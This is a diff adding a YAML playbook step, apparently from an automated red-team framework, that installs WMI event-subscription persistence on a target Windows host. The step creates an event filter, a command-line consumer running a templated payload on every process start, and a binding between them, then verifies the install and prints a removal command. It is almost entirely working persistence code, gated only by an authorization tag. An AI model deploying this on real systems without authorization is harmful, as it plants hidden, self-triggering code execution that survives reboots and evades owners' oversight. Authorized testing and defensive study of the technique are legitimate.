@@ -1,0 +1,90 @@
+id: persist-wmi-subscription
+match:
+  goal_type: [post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "WMI event-subscription persistence on authorized {host}: creates the __EventFilter, CommandLineEventConsumer and __FilterToConsumerBinding named forge-{task_id} so {wmi_payload} runs on a process-start event, printing one machine-readable inverse_json record that removes all three objects. persist-restore and ticket-31 cleanup replay the inverse. The guard requires powershell and skips cleanly otherwise; output is masked and nothing is downloaded."
+vars: [wmi_payload]
+noise: 5
+entry: admin
+produces:
+  - persistence
+reversible: true
+preconditions:
+  - target-authorization-confirmed
+  - admin
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        for b in bash powershell timeout; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v powershell >/dev/null 2>&1; then
+          echo "skip=persist-wmi-subscription missing=powershell"
+          exit 0
+        fi
+      guard_tools: "bash powershell timeout"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        command -v powershell >/dev/null 2>&1 || { echo "powershell=absent wmi_subscription=skipped"; exit 0; }
+        printf '%s\n' 'inverse_json={"action":"create WMI subscription forge-{task_id}","inverse":"powershell -NoProfile -NonInteractive -Command \"Get-WmiObject -Namespace root\\subscription -Class __FilterToConsumerBinding | Where-Object { $_.Consumer.Name -eq \\\"forge-{task_id}\\\" } | Remove-WmiObject; Get-WmiObject -Namespace root\\subscription -Class CommandLineEventConsumer | Where-Object { $_.Name -eq \\\"forge-{task_id}\\\" } | Remove-WmiObject; Get-WmiObject -Namespace root\\subscription -Class __EventFilter | Where-Object { $_.Name -eq \\\"forge-{task_id}\\\" } | Remove-WmiObject\"","target":"WMI:forge-{task_id}"}'
+        timeout 45 powershell -NoProfile -NonInteractive -Command '
+        $name = "forge-{task_id}"
+        $filter = Set-WmiInstance -Class __EventFilter -Namespace root\subscription -Arguments @{
+          Name=$name; EventNamespace="root\cimv2"; QueryLanguage="WQL";
+          Query="SELECT * FROM Win32_ProcessStartTrace"
+        } -ErrorAction Stop
+        $consumer = Set-WmiInstance -Class CommandLineEventConsumer -Namespace root\subscription -Arguments @{
+          Name=$name; CommandLineTemplate="{wmi_payload}"
+        } -ErrorAction Stop
+        Set-WmiInstance -Class __FilterToConsumerBinding -Namespace root\subscription -Arguments @{
+          Filter=$filter; Consumer=$consumer
+        } -ErrorAction Stop | Out-Null
+        Write-Output "wmi_subscription=created name=$name"
+        ' 2>&1 | mask_secret | head -n 8
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        if command -v powershell >/dev/null 2>&1; then
+          timeout 20 powershell -NoProfile -NonInteractive -Command '
+          $n = "forge-{task_id}"
+          $c = Get-WmiObject -Namespace root\subscription -Class __EventFilter -ErrorAction SilentlyContinue | Where-Object { $_.Name -eq $n }
+          if ($c) { Write-Output "wmi_verify=active name=$n" } else { Write-Output "wmi_verify=absent name=$n" }
+          ' 2>&1 | tail -n 2
+        else
+          echo "wmi_verify=skipped powershell=absent"
+        fi
+        echo "wmi_inverse=ready remove the three forge-{task_id} subscription objects"
+    needs_llm: false
+    timeout_seconds: 25
+    continue_on_error: false
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Decide whether the forge-{task_id} WMI subscription on {host} stays or is restored now. The recorded inverse removes exactly the filter, consumer and binding with that name; prefer restoring when a service or scheduled task already gives the same trigger.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
